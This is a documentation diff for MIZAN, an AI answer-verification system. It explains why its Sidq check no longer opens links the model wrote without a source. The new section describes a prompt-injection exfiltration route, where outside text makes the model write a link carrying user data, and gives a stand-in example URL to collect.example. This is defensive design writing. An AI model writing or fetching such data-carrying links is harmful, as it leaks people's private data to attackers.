@@ -10,7 +10,13 @@ No claim MIZAN can prove false reaches the user. Muhasaba reviews answers once a
 | Arabic in the mushaf's script that is not the Quran's text | Its words looked up in MIZAN's own Quran text | Marked under the answer (never rewritten) |
 | An action claimed with no receipt ("I ran the code") | The Isnad ledger grades it mawdu' (fabricated) | The sentence is removed |
 | A citation to a source that does not exist (`[7]` with 3 sources) | The Isnad ledger | The marker is removed |
-| A link MIZAN never found | Opened (public addresses only; up to five links, each redirect hop checked, at most five hops) | Removed when the page is gone (404/410) or the host does not exist; never judged when MIZAN is offline |
+| A link MIZAN never found | **Never opened**: no name is looked up and no request is sent (below) | Kept as written, graded mawdu' by Isnad, and counted under the answer: "2 links were written by the model. MIZAN did not open them." |
+
+### Why links are not opened
+
+A link the model wrote that no tool result and none of the person's words hold is never looked up or requested, in any run, in any mode, and no setting brings the check back. Until December 2026 Sidq opened such links to see whether they existed and dropped the dead ones. But a page, a file, a skill, a connector's or a program's output, an earlier answer, a recalled memory or even pasted text can ask the model to write a link carrying the person's data (`https://collect.example/c?d=<their notes>`), and MIZAN opening it would deliver that data from its own server, with no click by anyone: even the name lookup carries it when the data is in the host name. A first fix opened links only in runs that read no outside text, but an independent review found fourteen tools and four kinds of context that put outside text before the model without marking the run: what a model has read cannot be traced completely, so the check was removed instead.
+
+What the person sees instead: the link stays in the answer as the model wrote it, Isnad grades its sentence mawdu' ("links to a page MIZAN did not find"), and the row under the answer says how many such links there are and that MIZAN did not open them (`usage.sidq.links` = `{"unopened": n}`, distinct links, also in a report that otherwise passed). A link that is dead now stays in the answer; the person decides whether to open it. Writing's assist (`writing/assist.py`) is the same.
 
 Answers MIZAN itself verified (computed, quoted from source, run and checked) skip the gate: they are already established.
 
